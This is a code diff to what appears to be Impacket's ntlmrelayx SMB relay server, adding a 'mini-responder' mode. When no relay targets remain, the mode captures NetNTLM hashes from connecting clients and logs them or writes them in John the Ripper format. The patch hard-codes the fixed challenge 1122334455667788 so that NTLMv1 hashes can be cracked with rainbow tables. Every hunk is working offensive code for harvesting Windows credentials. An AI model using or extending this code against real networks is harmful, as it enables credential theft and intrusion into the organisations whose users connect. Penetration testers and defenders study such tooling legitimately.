@@ -45,6 +45,13 @@ from impacket.examples.ntlmrelayx.utils.targetsutils import TargetsProcessor
 from impacket.smbserver import decodeSMBString, encodeSMBString
 from impacket.smb3structs import SMB2Error
 
+
+def _should_capture_locally(config):
+    """Return True when hash capture is enabled (dumpHashes / outputFile) and
+    we should act as a mini-responder instead of dropping the connection."""
+    return config.outputFile is not None or config.dumpHashes is True
+
+
 def auth_callback(smbServer, connData, domain_name, user_name, host_name):
     user = user_name
     if domain_name:
@@ -97,6 +104,10 @@ class SMBRelayServer(Thread):
 
         if self.config.SMBServerChallenge is not None:
             smbConfig.set('global', 'challenge', self.config.SMBServerChallenge)
+        elif _should_capture_locally(self.config):
+            # Fixed challenge for local hash capture – enables NTLMv1
+            # rainbow-table / crack.sh lookups.
+            smbConfig.set('global', 'challenge', '1122334455667788')
 
         # IPC always needed
         smbConfig.add_section('IPC$')
@@ -155,13 +166,22 @@ class SMBRelayServer(Thread):
                 if self.config.keepRelaying:
                     self.config.target.reloadTargets(full_reload=True)
                     self.target = self.targetprocessor.getTarget(multiRelay=False)
+                elif _should_capture_locally(self.config):
+                    # No relay targets, but hash capture is enabled –
+                    # act as a mini-responder to collect the NetNTLM hash.
+                    connData['localCapture'] = True
+                    relayInitialAuthentication = False
+                    LOG.info("(SMB): Connection from %s, no relay targets left. "
+                             "Capturing NetNTLM hash locally." % connData['ClientIP'])
+                    smbServer.setConnectionData(connId, connData)
                 else:
                     LOG.info('(SMB): Connection from %s controlled, but there are no more targets left!' % connData['ClientIP'])
                     respPacket['Status'] = STATUS_BAD_NETWORK_NAME
                     respPacket['Data'] = SMB2Error()
                     return None, [respPacket], STATUS_BAD_NETWORK_NAME
 
-            LOG.info("(SMB): Received connection from %s, attacking target %s://%s" % (connData['ClientIP'], self.target.scheme, self.target.netloc))
+            if self.target is not None:
+                LOG.info("(SMB): Received connection from %s, attacking target %s://%s" % (connData['ClientIP'], self.target.scheme, self.target.netloc))
         else:
             # Prefer relaying the first authentication to an unrestricted target.
             # If only username-bound targets remain, SessionSetup falls back to
@@ -171,6 +191,11 @@ class SMBRelayServer(Thread):
                 relayInitialAuthentication = True
                 LOG.info("(SMB): Received connection from %s, attacking target %s://%s before identity discovery" %
                          (connData['ClientIP'], self.target.scheme, self.target.netloc))
+            elif _should_capture_locally(self.config):
+                connData['localCapture'] = True
+                LOG.info("(SMB): Connection from %s, no relay targets left. "
+                         "Capturing NetNTLM hash locally." % connData['ClientIP'])
+                smbServer.setConnectionData(connId, connData)
 
         if relayInitialAuthentication:
             try:
@@ -276,6 +301,11 @@ class SMBRelayServer(Thread):
 
     def SmbSessionSetup(self, connId, smbServer, recvPacket):
         connData = smbServer.getConnectionData(connId, checkStatus = False)
+
+        # Mini-responder: if we flagged this connection for local capture,
+        # handle the NTLM exchange ourselves to grab the NetNTLM hash.
+        if connData.get('localCapture'):
+            return self._handle_local_capture_smb2(connId, smbServer, recvPacket)
 
         #############################################################
         # SMBRelay
@@ -476,6 +506,86 @@ class SMBRelayServer(Thread):
 
         return [respSMBCommand], None, errorCode
 
+    # ------------------------------------------------------------------
+    # Mini-responder: local NTLM capture when no relay targets remain
+    # ------------------------------------------------------------------
+    def _log_captured_hash(self, challenge, authenticateMessage, connData):
+        """Format the NetNTLM hash and log / write it exactly like the
+        normal relay path does."""
+        ntlm_hash_data = outputToJohnFormat(
+            challenge, authenticateMessage['user_name'],
+            authenticateMessage['domain_name'],
+            authenticateMessage['lanman'], authenticateMessage['ntlm'])
+        if ntlm_hash_data:
+            if self.server.getDumpHashes():
+                LOG.info("(SMB) [mini-responder]: %s" % ntlm_hash_data['hash_string'])
+            if self.server.getJTRdumpPath() != '':
+                writeJohnOutputToFile(ntlm_hash_data['hash_string'],
+                                      ntlm_hash_data['hash_version'],
+                                      self.server.getJTRdumpPath())
+
+    def _handle_local_capture_smb2(self, connId, smbServer, recvPacket):
+        """Handle SMBv2 SessionSetup locally by delegating to the SMBSERVER's
+        built-in auth handler which correctly handles the full SPNEGO/NEGOEX/NTLM
+        negotiation (including the 3-round-trip flow modern Windows clients use).
+        After auth completes we explicitly log the captured hash, since the
+        smbserver logger is set to CRITICAL and suppresses it."""
+        respCommands, respPackets, errorCode = self.origSmbSessionSetup(connId, smbServer, recvPacket)
+
+        # Strip the Guest flag just like the multi-relay local-auth path does
+        if respCommands and 'SessionFlags' in respCommands[0].fields:
+            respCommands[0]['SessionFlags'] = 0x00
+
+        # After auth completes (STATUS_SUCCESS), explicitly log the hash.
+        # The SMBSERVER already wrote it to the JTR dump file (if -of set),
+        # but its console logging is suppressed by the CRITICAL log level.
+        if errorCode == STATUS_SUCCESS:
+            connData = smbServer.getConnectionData(connId, checkStatus=False)
+            if 'AUTHENTICATE_MESSAGE' in connData and 'CHALLENGE_MESSAGE' in connData:
+                authenticateMessage = connData['AUTHENTICATE_MESSAGE']
+                self.authUser = authenticateMessage.getUserString()
+                LOG.info("(SMB) [mini-responder]: Captured NetNTLM hash from %s@%s (no relay targets)" %
+                         (self.authUser, connData['ClientIP']))
+                try:
+                    ntlm_hash_data = outputToJohnFormat(
+                        connData['CHALLENGE_MESSAGE']['challenge'],
+                        authenticateMessage['user_name'],
+                        authenticateMessage['domain_name'],
+                        authenticateMessage['lanman'],
+                        authenticateMessage['ntlm'])
+                    if ntlm_hash_data and self.server.getDumpHashes():
+                        LOG.info("(SMB) [mini-responder]: %s" % ntlm_hash_data['hash_string'])
+                except Exception as e:
+                    LOG.debug("(SMB) [mini-responder]: Error formatting hash: %s" % str(e))
+
+        return respCommands, respPackets, errorCode
+
+    def _handle_local_capture_smb1(self, connId, smbServer, SMBCommand, recvPacket):
+        """Handle SMBv1 SessionSetupAndX locally by delegating to the SMBSERVER's
+        built-in auth handler, then explicitly logging the captured hash."""
+        respCommands, respPackets, errorCode = self.origSmbSessionSetupAndX(connId, smbServer, SMBCommand, recvPacket)
+
+        if errorCode == STATUS_SUCCESS:
+            connData = smbServer.getConnectionData(connId, checkStatus=False)
+            if 'AUTHENTICATE_MESSAGE' in connData and 'CHALLENGE_MESSAGE' in connData:
+                authenticateMessage = connData['AUTHENTICATE_MESSAGE']
+                self.authUser = authenticateMessage.getUserString()
+                LOG.info("(SMB) [mini-responder]: Captured NetNTLM hash from %s@%s (no relay targets)" %
+                         (self.authUser, connData['ClientIP']))
+                try:
+                    ntlm_hash_data = outputToJohnFormat(
+                        connData['CHALLENGE_MESSAGE']['challenge'],
+                        authenticateMessage['user_name'],
+                        authenticateMessage['domain_name'],
+                        authenticateMessage['lanman'],
+                        authenticateMessage['ntlm'])
+                    if ntlm_hash_data and self.server.getDumpHashes():
+                        LOG.info("(SMB) [mini-responder]: %s" % ntlm_hash_data['hash_string'])
+                except Exception as e:
+                    LOG.debug("(SMB) [mini-responder]: Error formatting hash: %s" % str(e))
+
+        return respCommands, respPackets, errorCode
+
     def smb2TreeConnect(self, connId, smbServer, recvPacket):
         connData = smbServer.getConnectionData(connId)
         authenticateMessage = connData['AUTHENTICATE_MESSAGE']
@@ -499,8 +609,18 @@ class SMBRelayServer(Thread):
                     self.config.target.reloadTargets(full_reload=True)
                     self.target = self.targetprocessor.getTarget(multiRelay=False)
                 else:
-                    # No more targets to process, just let the victim to fail later
-                    LOG.info('(SMB): Connection from %s@%s controlled, but there are no more targets left!' % (self.authUser, connData['ClientIP']))
+                    # No more targets to process.
+                    # If hash capture is enabled and the original local auth
+                    # stored the challenge, log the NetNTLM hash now.
+                    # Skip if localCapture already logged it in SessionSetup.
+                    if _should_capture_locally(self.config) and 'CHALLENGE_MESSAGE' in connData \
+                            and not connData.get('localCapture'):
+                        LOG.info("(SMB) [mini-responder]: No relay targets for %s@%s, logging captured hash." %
+                                 (self.authUser, connData['ClientIP']))
+                        self._log_captured_hash(connData['CHALLENGE_MESSAGE']['challenge'],
+                                                authenticateMessage, connData)
+                    elif not _should_capture_locally(self.config):
+                        LOG.info('(SMB): Connection from %s@%s controlled, but there are no more targets left!' % (self.authUser, connData['ClientIP']))
                     return self.origsmb2TreeConnect (connId, smbServer, recvPacket)
 
             LOG.info('(SMB): Connection from %s@%s controlled, attacking target %s://%s' % (self.authUser, connData['ClientIP'], self.target.scheme, self.target.netloc))
@@ -574,11 +694,17 @@ class SMBRelayServer(Thread):
                 if self.config.keepRelaying:
                     self.config.target.reloadTargets(full_reload=True)
                     self.target = self.targetprocessor.getTarget(multiRelay=False)
+                elif _should_capture_locally(self.config):
+                    connData['localCapture'] = True
+                    LOG.info("(SMB): Connection from %s, no relay targets left. "
+                             "Capturing NetNTLM hash locally." % connData['ClientIP'])
+                    smbServer.setConnectionData(connId, connData)
                 else:
                     LOG.info('(SMB): Connection from %s controlled, but there are no more targets left!' % connData['ClientIP'])
                     return [smb.SMBCommand(smb.SMB.SMB_COM_NEGOTIATE)], None, STATUS_BAD_NETWORK_NAME
 
-            LOG.info("(SMB): Received connection from %s, attacking target %s://%s" % (connData['ClientIP'], self.target.scheme, self.target.netloc))
+            if self.target is not None:
+                LOG.info("(SMB): Received connection from %s, attacking target %s://%s" % (connData['ClientIP'], self.target.scheme, self.target.netloc))
         else:
             # Prefer relaying the first authentication to an unrestricted target.
             # If only username-bound targets remain, SessionSetup falls back to
@@ -588,6 +714,11 @@ class SMBRelayServer(Thread):
                 relayInitialAuthentication = True
                 LOG.info("(SMB): Received connection from %s, attacking target %s://%s before identity discovery" %
                          (connData['ClientIP'], self.target.scheme, self.target.netloc))
+            elif _should_capture_locally(self.config):
+                connData['localCapture'] = True
+                LOG.info("(SMB): Connection from %s, no relay targets left. "
+                         "Capturing NetNTLM hash locally." % connData['ClientIP'])
+                smbServer.setConnectionData(connId, connData)
 
         if relayInitialAuthentication:
             try:
@@ -627,6 +758,10 @@ class SMBRelayServer(Thread):
     def SmbSessionSetupAndX(self, connId, smbServer, SMBCommand, recvPacket):
 
         connData = smbServer.getConnectionData(connId, checkStatus = False)
+
+        # Mini-responder: if flagged for local capture, handle NTLM locally.
+        if connData.get('localCapture'):
+            return self._handle_local_capture_smb1(connId, smbServer, SMBCommand, recvPacket)
 
         #############################################################
         # SMBRelay
@@ -927,8 +1062,15 @@ class SMBRelayServer(Thread):
                     self.config.target.reloadTargets(full_reload=True)
                     self.target = self.targetprocessor.getTarget(multiRelay=False)
                 else:
-                    # No more targets to process, just let the victim to fail later
-                    LOG.info('(SMB): Connection from %s@%s controlled, but there are no more targets left!' % (self.authUser, connData['ClientIP']))
+                    # Skip if localCapture already logged it in SessionSetup.
+                    if _should_capture_locally(self.config) and 'CHALLENGE_MESSAGE' in connData \
+                            and not connData.get('localCapture'):
+                        LOG.info("(SMB) [mini-responder]: No relay targets for %s@%s, logging captured hash." %
+                                 (self.authUser, connData['ClientIP']))
+                        self._log_captured_hash(connData['CHALLENGE_MESSAGE']['challenge'],
+                                                authenticateMessage, connData)
+                    elif not _should_capture_locally(self.config):
+                        LOG.info('(SMB): Connection from %s@%s controlled, but there are no more targets left!' % (self.authUser, connData['ClientIP']))
                     return self.origsmbComTreeConnectAndX (connId, smbServer, SMBCommand, recvPacket)
 
             LOG.info('(SMB): Connection from %s@%s controlled, attacking target %s://%s' % (self.authUser, connData['ClientIP'], self.target.scheme, self.target.netloc))
